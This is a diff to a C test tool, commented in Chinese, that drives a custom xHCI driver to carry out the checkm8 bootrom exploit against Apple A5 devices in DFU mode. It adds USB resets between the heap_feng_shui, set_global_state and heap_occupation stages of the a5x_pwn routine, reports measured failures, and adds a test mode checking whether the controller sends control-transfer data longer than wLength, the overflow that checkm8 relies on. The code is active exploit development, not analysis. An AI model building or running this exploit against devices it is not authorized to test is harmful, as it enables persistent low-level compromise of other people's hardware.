@@ -58,6 +58,7 @@ typedef struct {
     unsigned long  outcc;
     unsigned long  outnt;
     unsigned long  dataLen;            /* 数据阶段实际长度；0 = 同 len（A5 溢出用） */
+    unsigned long  outresid;           /* 传输事件原始 residual */
 } CTRL_REQ;
 
 typedef struct {
@@ -69,6 +70,7 @@ static HANDLE h;
 
 /* 通用控制传输：返回 NTSTATUS 结果码，*pcc 带回 xHCI 完成码，数据拷到 out */
 static unsigned short g_ctrl_to = 1500;   /* 控制传输超时 ms，可按抓包调整 */
+static unsigned long g_lastResid = 0;     /* 最近一次传输事件的原始 residual */
 
 
 /* ================= 全量埋点（对比 macOS 抓包用）=================
@@ -140,6 +142,7 @@ static int do_ctrl(int rt, int req, int val, int idx, int len,
     int r = ioctl(IMAG_XHCI_CTRL, &q, sizeof(q), buf, sizeof(buf), &got);
     CTRL_REQ *rr = (CTRL_REQ *)buf;
     if (pcc) *pcc = rr->outcc;
+    g_lastResid = rr->outresid;
     if (outbuf) memcpy(outbuf, buf + sizeof(CTRL_REQ), len > 0 && len < 4096 ? len : 0);
     tlog_row(rt, req, val, idx, len, len, (pcc ? *pcc : 0), now_us() - _t0);
     return r;
@@ -186,7 +189,7 @@ typedef struct {
     unsigned short dataLen;      /* 0 = 与 len 相同；否则数据阶段单独长度 */
     unsigned long  setupDelayUs; /* SETUP 与数据之间的间隙 */
     unsigned long  delayUs;
-    unsigned long  outcc, outsent, outnt, outrestart;
+    unsigned long  outcc, outsent, outnt, outrestart, outresid;
     unsigned long  outdata[4];
 } ASYNC_REQ;
 
@@ -255,6 +258,7 @@ static unsigned long async_ctrl(int rt, int req, int val, int idx, int len,
     }
     ASYNC_REQ *rr = (ASYNC_REQ *)outbuf;
     if (sent) *sent = rr->outsent;
+    g_lastResid = rr->outresid;
     memcpy(g_a5LastData, rr->outdata, sizeof(g_a5LastData));
     g_lastRst = rr->outrestart;
     tlog_row(rt, req, val, idx, len, (int)rr->outsent, rr->outcc, now_us() - _t0);
@@ -1021,8 +1025,10 @@ static int do_ctrl_out(int rt, int req, int val, int idx, int len, const unsigne
     memcpy(inbuf, &q, sizeof(q));
     if (len && data) memcpy(inbuf + sizeof(q), data, len);
     DWORD g = 0;
+    ZeroMemory(outbuf, sizeof(outbuf));
     int r = ioctl(IMAG_XHCI_CTRL, inbuf, sizeof(q) + len, outbuf, sizeof(outbuf), &g);
     if (pcc) *pcc = ((CTRL_REQ *)outbuf)->outcc;
+    g_lastResid = ((CTRL_REQ *)outbuf)->outresid;
     tlog_row(rt, req, val, idx, len, len, (pcc ? *pcc : 0), now_us() - _t0);
     return r;
 }
@@ -1084,8 +1090,10 @@ static int do_ctrl_out_ex(int rt, int req, int val, int idx, int wlen,
     q.timeout = (unsigned short)timeout;
     memcpy(inbuf, &q, sizeof(q));
     if (dlen && data) memcpy(inbuf + sizeof(q), data, dlen);
+    ZeroMemory(outbuf, sizeof(outbuf));
     r = ioctl(IMAG_XHCI_CTRL, inbuf, sizeof(q) + dlen, outbuf, sizeof(outbuf), &g);
     if (pcc) *pcc = ((CTRL_REQ *)outbuf)->outcc;
+    g_lastResid = ((CTRL_REQ *)outbuf)->outresid;
     tlog_row(rt, req, val, idx, wlen, dlen, (pcc ? *pcc : 0), now_us() - _t0);
     return r;
 }
@@ -2402,6 +2410,17 @@ static int a5x_pwn(unsigned long port)
         return 6;
     }
 
+    /* 参考实现（checkm8-a5.ino 主循环）在 heap_feng_shui 返回后调
+       Usb.setUsbTaskState(RESET_DEVICE) 做一次 USB 总线复位再重新枚举。
+       620 次 leak 每条都只发了 SETUP + IN 就丢下，设备侧还挂着半截控制传输；
+       不复位直接进阶段 2，第一条 21/01 w=0x40 会一直等不到完成事件
+       （2026-12-17 实测：cc=0xFFFF0020，随后 GET_STATUS 全部超时）。 */
+    if (!getenv("A5X_NO_STAGE_RESET")) {
+        printf("      USB reset（heap_feng_shui → set_global_state）\n");
+        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        Sleep(500);
+    }
+
     /* ---------------- 阶段 2：set global state ---------------- */
     tlog_mark("A5-2");
     printf("[2/3] set global state\n");
@@ -2574,12 +2593,23 @@ static int a5x_pwn(unsigned long port)
         }
     }
 
+    /* 参考主循环在 set_global_state 返回后也会做一次 USB 总线复位 + 重新枚举，
+       然后才进 heap_occupation（参考 trace 里这里隔了 >65ms 才出现下一条
+       GET_STATUS）。少了这次复位，阶段 3 的 no_leak/overwrite 会被挂在阶段 2
+       大包残留的半截控制传输上（2026-12-17 实测：no_leak 0xFFFF0020，
+       overwrite 只发出 64/128，payload 只发出 640/704）。 */
+    if (!getenv("A5X_NO_STAGE_RESET")) {
+        printf("      USB reset（set_global_state → heap_occupation）\n");
+        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        Sleep(500);
+    }
+
     /* ---------------- 阶段 3：heap occupation ---------------- */
     tlog_mark("A5-3");
     printf("[3/3] heap occupation\n");
     /* 参考实现会打印 "DFU state before stage3 = 7"——状态 7 = dfuMANIFEST-SYNC。
        这是阶段 2 是否把设备带对了地方的硬指标，我们直接对比。 */
-    if (!getenv("A5X_FAST3") && !getenv("A5X_FAST_BIG_ASYNC")) {
+    if (!getenv("A5X_FAST3")) {
         printf("      >>> 进入阶段3前状态 = %d  （参考是 7）\n", a7_dfu_state());
     }
     if (getenv("A5X_STAGE3_ASYNC")) {
@@ -3481,6 +3511,68 @@ int main(int argc, char **argv)
         cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0x80, NULL, 3000, &sent);
         printf("[5] 完整 async 对照  cc=%lX sent=0x%lX data=%08lX %08lX\n",
                cc, sent, g_a5LastData[0], g_a5LastData[1]);
+        return 0;
+    }
+
+    /* ---- TD 形状验证（2026-12-17）----
+       验证修正后的控制传输 TRB：Setup 无 CH；单条 Data Stage TRB 的长度可以
+       > wLength（xHCI §4.11.2.2：xHC shall NOT check total size == wLength）。
+       判据是驱动回报的原始 residual（resid）：
+         dlen=64  → 正常应 cc=1, resid=0
+         dlen=128 → 若硬件真发了 128B，resid=0（sent=128）；若被截断到 wLength，
+                    应是 resid=64（sent=64）或 TRB Error。
+       用法：xtest tdtest [port]   （设 A5SP_BARE=1 走 BSR=1 裸模式） */
+    if (argc > 1 && strcmp(argv[1], "tdtest") == 0) {
+        int port = (argc > 2) ? atoi(argv[2]) : 1;
+        unsigned long v = getenv("A5SP_BARE") ? 1 : 0;
+        unsigned long die[2], cc = 0, sent = 0, resid = 0;
+        unsigned char buf[0x200];
+        char ser[256];
+
+        ioctl(IMAG_XHCI_SETBSR, &v, sizeof(v), NULL, 0, NULL);
+        printf("BSR=%lu port=%d\n", v, port);
+
+#define TDRESET() do { \
+        die[0] = (ULONG)port; die[1] = 0x103; \
+        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL); \
+        Sleep(300); \
+        ZeroMemory(ser, sizeof(ser)); \
+        read_serial(ser, sizeof(ser)); \
+        printf("  reset -> %s\n", ser[0] ? ser : "(读不到)"); \
+        ZeroMemory(buf, sizeof(buf)); cc = 0; \
+        do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc); \
+        printf("  baseline GET_STATUS cc=%lu state=%d\n", cc, (int)buf[4]); \
+    } while (0)
+
+        TDRESET();
+        /* [I] 非破坏性验证：IN 方向 GET_DESCRIPTOR 的 wLength=0x40、Data Stage
+           TRB 长度=0x80（128）。设备按 SETUP 的 wLength 最多回 0x40 字节
+           （短包）；若 xHC 按 TRB Length 办事，residual 应为 0x40（128-64），
+           cc 可能是短包 13；若 xHC 偷偷按 wLength 截断，residual 会是 0。 */
+        ZeroMemory(buf, sizeof(buf));
+        g_lastResid = 0; cc = 0;
+        do_ctrl_out_ex(0x80, 6, 0x0304, 0x040A, 0x40, NULL, 0x80, 300, &cc);
+        printf("[I] 80/06 desc w=0x40 data=0x80 sync cc=%lu resid=0x%lX\n", cc, g_lastResid);
+        ZeroMemory(buf, sizeof(buf)); cc = 0;
+        do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+        printf("    GET_STATUS cc=%lu state=%d\n", cc, (int)buf[4]);
+
+        /* [C] 00/00 必须在干净的 dfuIDLE(state=2) 下测（前面别做 DNLOAD，
+           否则 DFU 状态会变成 5 且端口复位不恢复）。异步 + Stop 3ms
+           取 data stage 的 residual：若 xHC 真发完 128B，Stop 应停在状态阶段
+           → resid=0、sent=0x80；若只发 64B 就停住 → resid=0x40。 */
+        TDRESET();
+        memset(buf, 0xCC, sizeof(buf));
+        g_asyncDataLen = 0x80; g_asyncSetupDelay = 0; g_lastResid = 0; cc = 0; sent = 0;
+        cc = async_ctrl(0x00, 0x00, 0, 0, 0x40, buf, 3000, &sent);
+        g_asyncDataLen = 0;
+        resid = g_lastResid;
+        printf("[C] 00/00 w=0x40 data=0x80 async(Stop 3ms) cc=0x%lX sent=0x%lX resid=0x%lX\n",
+               cc, sent, resid);
+        ZeroMemory(buf, sizeof(buf)); cc = 0;
+        do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+        printf("    GET_STATUS after C cc=%lu state=%d\n", cc, (int)buf[4]);
+#undef TDRESET
         return 0;
     }
 
